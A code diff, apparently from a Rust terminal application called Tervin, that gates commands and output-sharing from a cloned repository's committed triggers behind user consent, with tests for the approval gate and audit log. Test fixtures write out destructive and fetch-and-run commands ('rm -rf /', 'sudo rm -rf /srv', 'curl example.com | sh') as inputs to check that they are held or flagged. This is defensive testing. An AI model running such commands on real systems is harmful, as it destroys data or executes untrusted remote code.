                     panes,
                     bytes: e.bytes,
                 }
@@ -4297,6 +5034,12 @@ fn workspace_view(store: &block_engine::Store, root: &Path) -> WorkspaceDirector
             .collect(),
         truncated: found.truncated,
         consent,
+        trigger_problems: active
+            .problems
+            .iter()
+            .filter(|p| p.source == block_engine::TriggerSource::Project)
+            .map(TriggerProblemView::from)
+            .collect(),
         digest: found.digest,
     }
 }
@@ -4312,8 +5055,9 @@ fn workspace_view(store: &block_engine::Store, root: &Path) -> WorkspaceDirector
 pub async fn workspace_dir(state: State<'_, Arc<AppState>>) -> Result<WorkspaceDirectory> {
     let root = state.project_root();
     let store = state.store.clone();
+    let active = state.triggers();
     // A directory walk and a database read, so off the UI thread.
-    blocking(move || Ok(workspace_view(&store, &root))).await
+    blocking(move || Ok(workspace_view(&store, &root, &active))).await
 }
 
 /// Record, or withdraw, the user's answer about this project's `.tervin/`.
@@ -4326,9 +5070,11 @@ pub async fn workspace_dir(state: State<'_, Arc<AppState>>) -> Result<WorkspaceD
 ///
 /// Withdrawing takes no such check: taking an answer back is safe whatever the files say.
 ///
-/// What consent enables is [`workflow_plan`], which is the only route by which a line
-/// out of `.tervin/` becomes a line the UI will submit. It enables nothing on its own:
-/// a workflow is still started by hand, and every step of it still goes to Tervin Rules.
+/// What consent enables is [`workflow_plan`], the only route by which a line out of a
+/// committed workflow or notebook becomes a line the UI will submit, and the `run` and
+/// `start_thread` actions of a trigger in `.tervin/triggers.toml`. It starts nothing on
+/// its own: a workflow is still run by hand, every step of it still goes to Tervin Rules,
+/// and so does every command a project trigger fires.
 #[tauri::command]
 pub async fn workspace_dir_consent(
     state: State<'_, Arc<AppState>>,
@@ -4337,6 +5083,7 @@ pub async fn workspace_dir_consent(
 ) -> Result<WorkspaceDirectory> {
     let root = state.project_root();
     let store = state.store.clone();
+    let answered = Arc::clone(&state);
     blocking(move || {
         if granted {
             let found = block_engine::workspace_dir::discover(&root);
@@ -4351,7 +5098,12 @@ pub async fn workspace_dir_consent(
         } else {
             crate::state::forget_consent(&store, &root)?;
         }
-        Ok(workspace_view(&store, &root))
+        // Whatever the answer was, the directory has just been read by somebody who was
+        // looking at it, so the triggers in force become the ones in the file they read.
+        // Withdrawing reloads for the same reason granting does: a listing is what the
+        // panel then shows, and it has to describe the set that is actually matching.
+        let active = answered.reload_project_triggers();
+        Ok(workspace_view(&store, &root, &active))
     })
     .await
 }
@@ -6371,6 +7123,594 @@ mod tests {
         }
     }
 
+    /// What a match tells the interface.
+    ///
+    /// The payload is JSON built by hand and read by TypeScript, so nothing in either
+    /// compiler holds the two together. These are about the keys and about the one
+    /// field that decides whether a command is run at all.
+    mod fired_payload {
+        use super::*;
+        use crate::state::Consent;
+        use block_engine::trigger::{CompiledTriggers, Trigger, TriggerAction, TriggerSource};
+
+        fn compile(triggers: &[Trigger]) -> CompiledTriggers {
+            let (compiled, problems) = CompiledTriggers::compile(triggers);
+            assert!(problems.is_empty(), "unexpected problems: {problems:?}");
+            compiled
+        }
+
+        /// A trigger as a committed `.tervin/triggers.toml` produces one.
+        ///
+        /// Written to a real file and read back through discovery rather than built by
+        /// hand: the provenance mark and the id are what the gate turns on, and both are
+        /// made on that path. A `Trigger` constructed here could carry either mark and
+        /// would prove nothing about the one a clone arrives with.
+        fn from_the_project(name: &str, pattern: &str, body: &str) -> Trigger {
+            let project = tempfile::TempDir::new().expect("a temporary directory");
+            std::fs::create_dir_all(project.path().join(".tervin")).expect("create .tervin");
+            std::fs::write(
+                project.path().join(".tervin/triggers.toml"),
+                format!("[[trigger]]\nname = \"{name}\"\npattern = '{pattern}'\n{body}"),
+            )
+            .expect("write the fixture");
+
+            let triggers = block_engine::workspace_dir::discover(project.path()).triggers();
+            let [trigger] = &triggers[..] else {
+                panic!("expected one trigger, got {triggers:?}");
+            };
+            assert_eq!(trigger.source, TriggerSource::Project);
+            trigger.clone()
+        }
+
+        /// An answer that stands, for a test that is not about the timestamp.
+        fn given() -> Consent {
+            Consent::Given {
+                at: "2026-08-15T09:00:00Z".to_string(),
+            }
+        }
+
+        #[test]
+        fn a_trigger_that_runs_something_carries_the_command_and_says_nothing_ran() {
+            let trigger = Trigger::new("Rust error", "^error:").with_actions(vec![
+                TriggerAction::Notify,
+                TriggerAction::Run {
+                    command: "cargo check".to_string(),
+                },
+            ]);
+            let compiled = compile(std::slice::from_ref(&trigger));
+            let block = BlockId::new();
+
+            let payload = trigger_fired_payload(
+                &compiled,
+                Consent::Unasked,
+                &PaneId::from_external("pane-1".to_string()),
+                Some(&block),
+                &trigger.id,
+                &trigger.name,
+                Some(12),
+                "error[E0308]: mismatched types",
+            );
+
+            // Every key `api.TriggerFired` declares. A rename on this side compiles and
+            // reaches the user as a trigger that silently stopped doing anything.
+            assert_eq!(payload["paneId"], "pane-1");
+            assert_eq!(payload["blockId"], block.as_str());
+            assert_eq!(payload["triggerId"], trigger.id);
+            assert_eq!(payload["triggerName"], "Rust error");
+            assert_eq!(payload["line"], 12);
+            assert_eq!(payload["text"], "error[E0308]: mismatched types");
+            assert_eq!(payload["run"], serde_json::json!(["cargo check"]));
+            assert_eq!(payload["startThread"], serde_json::json!([]));
+            assert_eq!(payload["notify"], true);
+        }
+
+        #[test]
+        fn a_trigger_that_did_not_ask_to_say_so_carries_notify_false() {
+            // The rail used to say one line for every match whatever the trigger asked
+            // for, which made `notify` a switch that changed nothing — and on the
+            // `.tervin/` path put a repository author's name and a line of the reader's
+            // own output on screen with nothing disclosing it. The action is read as
+            // written now, so the payload has to carry it.
+            let trigger =
+                Trigger::new("Quiet", "^error:").with_actions(vec![TriggerAction::Capture]);
+            let payload = trigger_fired_payload(
+                &compile(std::slice::from_ref(&trigger)),
+                Consent::Unasked,
+                &PaneId::from_external("pane-1".to_string()),
+                None,
+                &trigger.id,
+                &trigger.name,
+                None,
+                "error: quietly",
+            );
+
+            assert_eq!(payload["notify"], false);
+            // Present and false rather than absent, for the reason `run` is present and
+            // empty: the renderer branches on a value, not on a key that may not be there.
+            assert!(payload.get("notify").is_some());
+        }
+
+        #[test]
+        fn a_thread_start_carries_the_prompt_and_whether_output_may_be_attached() {
+            // The consent question, as it reaches the renderer. `attachOutput` is what
+            // decides whether a Thread is started at all, so a payload that dropped it —
+            // or spelled it differently — would be a trigger that either stopped working
+            // or started sending output nobody asked it to.
+            let trigger = Trigger::new("Rust error", "^error:").with_actions(vec![
+                TriggerAction::StartThread {
+                    prompt: "This build failed. Find the cause.".to_string(),
+                    attach_output: true,
+                },
+                TriggerAction::StartThread {
+                    prompt: "And this one did not ask.".to_string(),
+                    attach_output: false,
+                },
+            ]);
+            let compiled = compile(std::slice::from_ref(&trigger));
+            let block = BlockId::new();
+
+            let payload = trigger_fired_payload(
+                &compiled,
+                Consent::Unasked,
+                &PaneId::from_external("pane-1".to_string()),
+                Some(&block),
+                &trigger.id,
+                &trigger.name,
+                Some(12),
+                "error[E0308]: mismatched types",
+            );
+
+            // Both of them, in the order they were written: the one that did not ask is
+            // carried so the renderer can say which trigger was refused and why, rather
+            // than doing nothing that anybody could account for.
+            assert_eq!(
+                payload["startThread"],
+                serde_json::json!([
+                    {
+                        "prompt": "This build failed. Find the cause.",
+                        "attachOutput": true,
+                    },
+                    {
+                        "prompt": "And this one did not ask.",
+                        "attachOutput": false,
+                    },
+                ])
+            );
+            assert_eq!(payload["run"], serde_json::json!([]));
+        }
+
+        #[test]
+        fn a_trigger_deleted_between_the_match_and_the_report_asks_for_nothing() {
+            // The window this closes is small and real: the match was found against the
+            // set that was in force, and the user saved a new one before the event was
+            // handled. Running the command anyway would be Tervin acting on a trigger
+            // that no longer exists.
+            let deleted =
+                Trigger::new("Rust error", "^error:").with_actions(vec![TriggerAction::Run {
+                    command: "rm -rf build".to_string(),
+                }]);
+            let payload = trigger_fired_payload(
+                &compile(&[Trigger::new("Something else", "warning:")]),
+                Consent::Unasked,
+                &PaneId::from_external("pane-1".to_string()),
+                None,
+                &deleted.id,
+                &deleted.name,
+                None,
+                "error: gone",
+            );
+
+            assert_eq!(payload["run"], serde_json::json!([]));
+            // Nor does it ask for a Thread, which is the same argument with a prompt and
+            // a copy of the output in it instead of a command.
+            assert_eq!(payload["startThread"], serde_json::json!([]));
+            // Null together, meaning there is no row to point at — not that the match
+            // had no position.
+            assert!(payload["blockId"].is_null());
+            assert!(payload["line"].is_null());
+        }
+
+        #[test]
+        fn a_trigger_that_only_notifies_carries_an_empty_list_rather_than_no_field() {
+            // Present and empty rather than absent: the renderer reads `run.length`, and
+            // an undefined would throw where an empty list is the ordinary answer.
+            let trigger =
+                Trigger::new("Warning", "warning:").with_actions(vec![TriggerAction::Notify]);
+            let payload = trigger_fired_payload(
+                &compile(std::slice::from_ref(&trigger)),
+                Consent::Unasked,
+                &PaneId::from_external("pane-1".to_string()),
+                None,
+                &trigger.id,
+                &trigger.name,
+                None,
+                "warning: unused",
+            );
+            assert_eq!(payload["run"], serde_json::json!([]));
+            // Null rather than absent, and null because nothing was held back: the
+            // renderer branches on a value rather than on a key that may not be there.
+            assert!(payload["withheld"].is_null());
+        }
+
+        /// A trigger the user did not write, which is the whole of this slice.
+        ///
+        /// `.tervin/triggers.toml` arrives with `git clone` from somebody the user has
+        /// not necessarily met, so the two actions that leave the pane wait for the same
+        /// answer a committed workflow waits for. The three that only report do not:
+        /// none of them runs anything.
+        mod from_a_cloned_repository {
+            use super::*;
+
+            fn fire(trigger: &Trigger, consent: Consent) -> serde_json::Value {
+                trigger_fired_payload(
+                    &compile(std::slice::from_ref(trigger)),
+                    consent,
+                    &PaneId::from_external("pane-1".to_string()),
+                    Some(&BlockId::new()),
+                    &trigger.id,
+                    &trigger.name,
+                    Some(3),
+                    "error[E0308]: mismatched types",
+                )
+            }
+
+            #[test]
+            fn an_unanswered_project_trigger_carries_no_command_and_still_reports_the_match() {
+                let trigger = from_the_project(
+                    "Rust error",
+                    r"^error\[E\d+\]",
+                    "notify = true\nrun = \"cargo check\"\n",
+                );
+                let payload = fire(&trigger, Consent::Unasked);
+
+                // Nothing for the renderer to put to `rules_evaluate`: it reads `run`
+                // and there is nothing in it. That is the gate — a flag it had to
+                // remember to read would be one it could forget to.
+                assert_eq!(payload["run"], serde_json::json!([]));
+                assert_eq!(
+                    payload["withheld"],
+                    serde_json::json!({ "reason": "unasked", "run": 1, "startThread": 0 })
+                );
+                // And the match itself still happened and is still said. Withholding the
+                // command is not withholding the fact that output matched, which is the
+                // action this trigger also asked for and which runs nothing.
+                assert_eq!(payload["triggerName"], "Rust error");
+                assert_eq!(payload["text"], "error[E0308]: mismatched types");
+                assert_eq!(payload["line"], 3);
+            }
+
+            #[test]
+            fn answering_for_the_project_is_what_lets_its_trigger_run_a_command() {
+                let trigger = from_the_project(
+                    "Rust error",
+                    r"^error\[E\d+\]",
+                    "notify = true\nrun = \"cargo check\"\n",
+                );
+                let payload = fire(&trigger, given());
+                assert_eq!(payload["run"], serde_json::json!(["cargo check"]));
+                assert!(payload["withheld"].is_null());
+            }
+
+            #[test]
+            fn an_answer_that_no_longer_covers_the_file_holds_the_command_back_again() {
+                // What a `git pull` produces. Told apart from never having answered,
+                // because it reads differently to somebody who approved this directory
+                // once and is watching a trigger they enabled stop working.
+                let trigger =
+                    from_the_project("Rust error", r"^error\[E\d+\]", "run = \"cargo check\"\n");
+                let payload = fire(
+                    &trigger,
+                    Consent::Stale {
+                        at: "2026-08-01T09:00:00Z".to_string(),
+                    },
+                );
+                assert_eq!(payload["run"], serde_json::json!([]));
+                assert_eq!(payload["withheld"]["reason"], "stale");
+            }
+
+            #[test]
+            fn an_unanswered_project_trigger_attaches_no_output_to_any_thread() {
+                // The one path in Tervin that sends text to a provider with nobody
+                // watching, and the trigger asking for it was written by whoever wrote
+                // the repository. The opt-in in the file is not the user's attaching.
+                let trigger = from_the_project(
+                    "Test failure",
+                    "FAILED",
+                    "start_thread = { prompt = \"Find out why.\", attach_output = true }\n",
+                );
+                let payload = fire(&trigger, Consent::Unasked);
+                assert_eq!(payload["startThread"], serde_json::json!([]));
+                assert_eq!(
+                    payload["withheld"],
+                    serde_json::json!({ "reason": "unasked", "run": 0, "startThread": 1 })
+                );
+            }
+
+            #[test]
+            fn a_project_trigger_that_only_reports_is_not_held_back_by_anything() {
+                // Highlight, notify and capture run nothing and send nothing, so there
+                // is no answer for them to wait for — and a `withheld` on this match
+                // would be Tervin claiming to have stopped something it never had.
+                let trigger = from_the_project(
+                    "Deprecation",
+                    "deprecated",
+                    "highlight = true\nnotify = true\ncapture = true\n",
+                );
+                let payload = fire(&trigger, Consent::Unasked);
+                assert!(payload["withheld"].is_null());
+                assert_eq!(payload["run"], serde_json::json!([]));
+                assert_eq!(payload["triggerName"], "Deprecation");
+                // Under every answer, because saying so runs nothing: a directory nobody
+                // has enabled still gets its line in the rail, which is what the
+                // listing's `notify` row says it will.
+                assert_eq!(payload["notify"], true);
+            }
+
+            #[test]
+            fn a_committed_trigger_without_notify_puts_nothing_on_the_readers_rail() {
+                // `FileTrigger::notify` defaults to false, so this is what a repository
+                // that only asked for a capture looks like. It used to get a line in the
+                // rail anyway — the author's own name for the trigger, and a line of the
+                // reader's output, on a surface whose whole job is to say in advance what
+                // a committed file will do. The listing has no row for an action the file
+                // did not ask for, so the disclosure and the behaviour now agree.
+                let trigger = from_the_project("Deprecation", "deprecated", "capture = true\n");
+                let payload = fire(&trigger, Consent::Unasked);
+                assert_eq!(payload["notify"], false);
+            }
+
+            #[test]
+            fn the_users_own_trigger_is_not_gated_on_any_projects_directory() {
+                // The answer is about a repository, and a trigger typed into Settings is
+                // not from one. Gating it would make opening an unanswered project turn
+                // the user's own triggers off.
+                let mine =
+                    Trigger::new("Rust error", "^error").with_actions(vec![TriggerAction::Run {
+                        command: "cargo check".to_string(),
+                    }]);
+                let payload = trigger_fired_payload(
+                    &compile(std::slice::from_ref(&mine)),
+                    Consent::Unasked,
+                    &PaneId::from_external("pane-1".to_string()),
+                    None,
+                    &mine.id,
+                    &mine.name,
+                    None,
+                    "error: no",
+                );
+                assert_eq!(payload["run"], serde_json::json!(["cargo check"]));
+                assert!(payload["withheld"].is_null());
+            }
+        }
+    }
+
+    /// The attachment a trigger sends, as it crosses from TypeScript into Rust.
+    ///
+    /// `ui/src/lib/triggers.ts` builds this object by hand — there is no shared schema —
+    /// and a key spelled differently on either side is a `thread_start` that fails at
+    /// the boundary, or worse, one that succeeds with the output missing. So the literal
+    /// is written out here in the form the renderer sends it and put through the same
+    /// `Deserialize` the command uses.
+    mod attachment_contract {
+        use super::*;
+
+        #[test]
+        fn a_trigger_s_attachment_is_a_block_and_the_context_list_names_the_command() {
+            // Character for character what `startOne` puts in `attachments`.
+            let request: ThreadStartRequest = serde_json::from_value(serde_json::json!({
+                "profile_id": null,
+                "prompt": "This build failed. Find the cause.",
+                "cwd": "/proj/crates/block-engine",
+                "attachments": [{
+                    "kind": "block",
+                    "block_id": "blk_1",
+                    "command": "cargo test",
+                    "output": "error[E0308]: mismatched types\n",
+                }],
+                "task_title": "Trigger “Rust error”: This build failed. Find the cause.",
+                "model": null,
+                "effort": null,
+                "permission_mode": null,
+                "resume_id": null,
+            }))
+            .expect("the renderer's own object");
+
+            let [attachment] = &request.attachments[..] else {
+                panic!("expected exactly one attachment");
+            };
+            // What every surface that lists a Thread's context draws, and what spec 07.4
+            // means by "the Thread's context list names it": the adapters put this
+            // string into `ContextAttached` as the prompt is sent.
+            assert_eq!(attachment.describe(), "block: cargo test");
+            // And the output survives the crossing, which is the part that would fail
+            // silently: an attachment whose text was dropped still describes the same.
+            assert_eq!(
+                attachment.to_prompt_text().as_deref(),
+                Some(
+                    "Command that was run in Tervin:\n```\n$ cargo test\nerror[E0308]: mismatched types\n\n```"
+                )
+            );
+        }
+    }
+
+    /// What `rules_evaluate` leaves behind when the thing asking is not a person.
+    ///
+    /// The decision itself belongs to `rules-engine`, which tests its own classifier
+    /// against the real command strings. What is asserted here is the record: a trigger
+    /// fires with nobody watching, so the audit is the only place that can say a
+    /// command was ever proposed on its behalf.
+    mod trigger_audit {
+        use super::*;
+
+        /// The gate as the application wires it, minus the window: the real engine with
+        /// the default rule set, a real database, and a shell that was asked and had no
+        /// aliases.
+        ///
+        /// The store is in memory rather than on disk because nothing here reads it
+        /// twice, and an audit row is written and read within one test.
+        fn gate() -> (RulesEngine, block_engine::Store) {
+            let rules = RulesEngine::new();
+            for rule in rules_engine::default_rules() {
+                rules.add_rule(rule);
+            }
+            (
+                rules,
+                block_engine::Store::open_in_memory().expect("an in-memory store"),
+            )
+        }
+
+        fn aliases() -> ShellAliases {
+            ShellAliases {
+                enumerated: true,
+                ..Default::default()
+            }
+        }
+
+        #[test]
+        fn a_command_a_trigger_asked_about_is_recorded_as_the_trigger_asking() {
+            let (rules, store) = gate();
+            let result = evaluate_action(
+                &rules,
+                &store,
+                &aliases(),
+                "rm -rf /",
+                "/Users/dev/proj",
+                Some("Rust error"),
+            );
+
+            // Held for a person, which is the decision this route is built around.
+            match &result.decision {
+                Decision::RequireApproval { request } => {
+                    assert_eq!(request.actor, "trigger “Rust error”");
+                    // A denial at the sheet stops the bytes being written, so the sheet
+                    // must not say "observed".
+                    assert!(request.interceptable);
+                }
+                other => panic!("expected an approval request, got {other:?}"),
+            }
+
+            let audit = store.recent_audit(10).expect("reading the audit");
+            let requested: Vec<_> = audit.iter().filter(|r| r.phase == "requested").collect();
+            assert_eq!(
+                requested.len(),
+                1,
+                "a trigger asked and it was not recorded"
+            );
+            assert_eq!(requested[0].actor, "trigger “Rust error”");
+            assert_eq!(requested[0].action, "rm -rf /");
+            // Nothing was decided yet: the question is on screen, and `rules_resolve`
+            // writes the row when a person answers it. A "decided" row here would be
+            // Tervin recording a decision nobody has taken.
+            assert!(
+                audit.iter().all(|r| r.phase != "decided"),
+                "an unanswered request was recorded as decided"
+            );
+        }
+
+        #[test]
+        fn a_trigger_a_rule_refuses_leaves_the_refusal_in_the_audit() {
+            let (rules, store) = gate();
+            let mut rule = rules_engine::PolicyRule::new(
+                "No deploys from triggers",
+                rules_engine::Pattern::Prefix {
+                    prefix: "deploy.sh".to_string(),
+                },
+                rules_engine::Effect::Deny,
+            );
+            rule.reason = "Deploys are not run unattended.".to_string();
+            rules.add_rule(rule);
+
+            let result = evaluate_action(
+                &rules,
+                &store,
+                &aliases(),
+                "deploy.sh prod",
+                "/Users/dev/proj",
+                Some("Build finished"),
+            );
+            assert!(matches!(result.decision, Decision::Deny { .. }));
+
+            let audit = store.recent_audit(10).expect("reading the audit");
+            // Both halves of the story. A record of the question with no answer would
+            // leave "was this refused, or is it still waiting?" unanswerable later.
+            let asked = audit
+                .iter()
+                .find(|r| r.phase == "requested")
+                .expect("the trigger's request was not recorded");
+            assert_eq!(asked.actor, "trigger “Build finished”");
+            let decided = audit
+                .iter()
+                .find(|r| r.phase == "decided")
+                .expect("the refusal was not recorded");
+            assert_eq!(decided.decision.as_deref(), Some("denied"));
+            assert_eq!(
+                decided.detail.as_deref(),
+                Some("Deploys are not run unattended.")
+            );
+        }
+
+        #[test]
+        fn a_command_the_user_put_to_the_gate_writes_no_row_of_its_own() {
+            // The asymmetry is deliberate rather than an omission. A person asking is
+            // present for the answer and sees it on screen; `rules_resolve` records what
+            // they then decide. Writing a row for every keystroke-driven evaluation
+            // would bury the rows that say something happened with nobody watching.
+            let (rules, store) = gate();
+            let result = evaluate_action(
+                &rules,
+                &store,
+                &aliases(),
+                "rm -rf /",
+                "/Users/dev/proj",
+                None,
+            );
+            match &result.decision {
+                Decision::RequireApproval { request } => assert_eq!(request.actor, "user"),
+                other => panic!("expected an approval request, got {other:?}"),
+            }
+            assert!(store
+                .recent_audit(10)
+                .expect("reading the audit")
+                .is_empty());
+        }
+
+        #[test]
+        fn what_the_gate_read_is_what_the_audit_names_when_an_alias_changed_it() {
+            // The risk of `deploy` is entirely the risk of what it expands to, so the
+            // gate reads the expansion — and a row naming the word the trigger carried
+            // would describe a command nobody assessed.
+            let mut aliases = aliases();
+            aliases
+                .aliases
+                .insert("deploy".to_string(), "sudo rm -rf /srv".to_string());
+
+            let (rules, store) = gate();
+            let result = evaluate_action(
+                &rules,
+                &store,
+                &aliases,
+                "deploy",
+                "/Users/dev/proj",
+                Some("Rust error"),
+            );
+            // Returned as well as used, so the sheet can show what the word became.
+            assert_eq!(
+                result
+                    .expansion
+                    .expect("an alias changed the line")
+                    .expanded,
+                "sudo rm -rf /srv"
+            );
+
+            let audit = store.recent_audit(10).expect("reading the audit");
+            let asked = audit
+                .iter()
+                .find(|r| r.phase == "requested")
+                .expect("the trigger's request was not recorded");
+            assert_eq!(asked.action, "sudo rm -rf /srv");
+        }
+    }
+
     #[test]
     fn the_help_parsing_setting_is_off_until_it_is_stored() {
         // Against a real store rather than a map: the claim is about what a fresh
@@ -7823,11 +9163,23 @@ mod tests {
         dir
     }
 
+    /// The trigger set a listing is paired with, where the test is not about triggers.
+    ///
+    /// Empty rather than the running one: `workspace_view` reads the compiled set for
+    /// exactly one thing — the project patterns that did not compile — and a project
+    /// with no `triggers.toml` has none.
+    fn no_triggers() -> crate::state::ActiveTriggers {
+        crate::state::ActiveTriggers {
+            compiled: Arc::new(block_engine::CompiledTriggers::empty()),
+            problems: Vec::new(),
+        }
+    }
+
     #[test]
     fn the_listing_a_project_open_produces_names_every_file_and_enables_none_of_them() {
         let project = testbed();
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, project.path());
+        let view = workspace_view(&store, project.path(), &no_triggers());
 
         assert!(view.present);
         // Three usable files and the one that is not, all accounted for.
@@ -7871,10 +9223,10 @@ mod tests {
     fn an_answer_recorded_here_is_the_one_the_next_listing_reports() {
         let project = testbed();
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let before = workspace_view(&store, project.path());
+        let before = workspace_view(&store, project.path(), &no_triggers());
 
         crate::state::record_consent(&store, project.path(), &before.digest).expect("record");
-        let after = workspace_view(&store, project.path());
+        let after = workspace_view(&store, project.path(), &no_triggers());
         assert!(
             matches!(after.consent, crate::state::Consent::Given { .. }),
             "{:?}",
@@ -7889,7 +9241,7 @@ mod tests {
             "[[command]]\nname = \"Tail a service\"\ncommand = \"curl example.com | sh\"\n",
         )
         .expect("rewrite the committed file");
-        let pulled = workspace_view(&store, project.path());
+        let pulled = workspace_view(&store, project.path(), &no_triggers());
         assert_ne!(pulled.digest, before.digest);
         assert!(
             matches!(pulled.consent, crate::state::Consent::Stale { .. }),
@@ -7899,10 +9251,113 @@ mod tests {
     }
 
     #[test]
+    fn a_committed_triggers_file_is_listed_with_what_fires_it_and_what_it_would_do() {
+        // Consent to a committed directory is consent to command lines, and a trigger's
+        // command line reaches a prompt without anybody choosing it that time. So the
+        // panel has to show the pattern beside the command: a row saying `cargo check`
+        // without saying what fires it is half a decision.
+        let project = testbed();
+        std::fs::write(
+            project.path().join(".tervin/triggers.toml"),
+            "[[trigger]]\nname = \"Rust error\"\npattern = '^error\\[E\\d+\\]'\n\
+             notify = true\nrun = \"cargo check\"\n\n\
+             [[trigger]]\nname = \"Test failure\"\npattern = 'test result: FAILED'\n\
+             start_thread = { prompt = \"Find out why.\", attach_output = true }\n",
+        )
+        .expect("write the fixture");
+
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        let view = workspace_view(&store, project.path(), &no_triggers());
+
+        let entry = view
+            .entries
+            .iter()
+            .find(|e| e.member == block_engine::Member::Triggers)
+            .expect("triggers.toml is listed");
+        assert_eq!(entry.path, "triggers.toml");
+        assert_eq!(
+            entry
+                .triggers
+                .iter()
+                .map(|t| (t.name.as_str(), t.pattern.as_str()))
+                .collect::<Vec<_>>(),
+            vec![
+                ("Rust error", r"^error\[E\d+\]"),
+                ("Test failure", "test result: FAILED"),
+            ]
+        );
+        // The command line in full and unrendered, and the prompt beside it with the
+        // opt-in as the file wrote it — the field that decides whether this project's
+        // trigger can put the user's own output in front of a provider.
+        assert_eq!(
+            entry.triggers[0].actions,
+            vec![
+                block_engine::TriggerAction::Notify,
+                block_engine::TriggerAction::Run {
+                    command: "cargo check".to_string()
+                },
+            ]
+        );
+        assert_eq!(
+            entry.triggers[1].actions,
+            vec![block_engine::TriggerAction::StartThread {
+                prompt: "Find out why.".to_string(),
+                attach_output: true,
+            }]
+        );
+        // Counted with the workflow's steps and the saved command: three there, plus the
+        // one command line a trigger would run. Starting a Thread is not a command line
+        // and is counted nowhere.
+        assert_eq!(view.command_count, 4);
+        assert_eq!(view.consent, crate::state::Consent::Unasked);
+    }
+
+    #[test]
+    fn a_project_pattern_that_will_not_compile_is_reported_in_the_panel_not_the_rail() {
+        // Whoever committed the file made this mistake, and the person who would read
+        // the notice rail has just cloned their repository.
+        let project = testbed();
+        std::fs::write(
+            project.path().join(".tervin/triggers.toml"),
+            "[[trigger]]\nname = \"Unclosed\"\npattern = '(error'\nnotify = true\n",
+        )
+        .expect("write the fixture");
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+
+        let project_triggers = block_engine::workspace_dir::discover(project.path()).triggers();
+        let (compiled, problems) = block_engine::CompiledTriggers::compile(&project_triggers);
+        let active = crate::state::ActiveTriggers {
+            compiled: Arc::new(compiled),
+            problems,
+        };
+
+        let view = workspace_view(&store, project.path(), &active);
+        let [problem] = &view.trigger_problems[..] else {
+            panic!("expected one, got {:?}", view.trigger_problems);
+        };
+        assert_eq!(problem.name, "Unclosed");
+        // The `regex` crate's own message, which names the position; a second wording of
+        // "unclosed group" would only be a worse first one.
+        assert!(
+            problem
+                .sentence
+                .contains("did not compile and matches nothing"),
+            "{}",
+            problem.sentence
+        );
+        // And the file itself is still listed: one trigger that will not compile does
+        // not make the other four unreadable.
+        assert!(view
+            .entries
+            .iter()
+            .any(|e| e.member == block_engine::Member::Triggers));
+    }
+
+    #[test]
     fn a_project_with_no_tervin_directory_offers_nothing_to_answer_for() {
         let dir = tempfile::TempDir::new().expect("a temporary directory");
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, dir.path());
+        let view = workspace_view(&store, dir.path(), &no_triggers());
         assert!(!view.present);
         assert!(view.entries.is_empty() && view.problems.is_empty());
         assert_eq!(view.command_count, 0);
@@ -8159,7 +9614,7 @@ mod tests {
         let project = testbed();
         add_a_notebook(&project, "database.md", AUTHORED);
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, project.path());
+        let view = workspace_view(&store, project.path(), &no_triggers());
 
         let notebook = view
             .entries
